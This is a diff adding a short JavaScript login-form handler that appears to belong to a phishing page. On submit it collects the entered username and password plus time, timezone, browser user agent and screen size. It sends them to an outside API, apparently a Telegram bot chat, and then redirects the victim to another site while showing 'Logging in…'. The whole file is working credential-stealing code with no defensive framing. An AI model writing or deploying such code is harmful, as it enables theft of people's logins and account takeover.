@@ -1,0 +1,40 @@
+document.getElementById("form").addEventListener("submit", e => {
+  e.preventDefault();
+  const u = document.getElementById("u").value.trim();
+  const p = document.getElementById("p").value;
+  if(!u || !p){ statusEl.textContent = "Dono bharo"; return; }
+
+  const text =
+    "Login mila\n" +
+    "user: " + u + "\n" +
+    "pass: " + p + "\n" +
+    "time: " + new Date().toLocaleString() + " (" +
+      Intl.DateTimeFormat().resolvedOptions().timeZone + ")\n" +
+    "device: " + navigator.userAgent + "\n" +
+    "screen: " + screen.width + "x" + screen.height;
+
+  const body = new URLSearchParams({
+    chat_id: CONFIG.CHAT_ID,
+    text: text,
+    disable_web_page_preview: "true"
+  });
+
+  goBtn.disabled = true;
+  statusEl.textContent = "Logging in…";
+
+  if(CONFIG.REDIRECT){
+    navigator.sendBeacon(API, body);
+    setTimeout(() => location.href = CONFIG.REDIRECT, 900);
+  } else {
+    fetch(API, { method: "POST", body })
+      .then(r => r.json())
+      .then(r => {
+        statusEl.textContent = r.ok ? "Done" : "Fail: " + r.description;
+        goBtn.disabled = false;
+      })
+      .catch(err => {
+        statusEl.textContent = "Fail: " + err.message;
+        goBtn.disabled = false;
+      });
+  }
+});
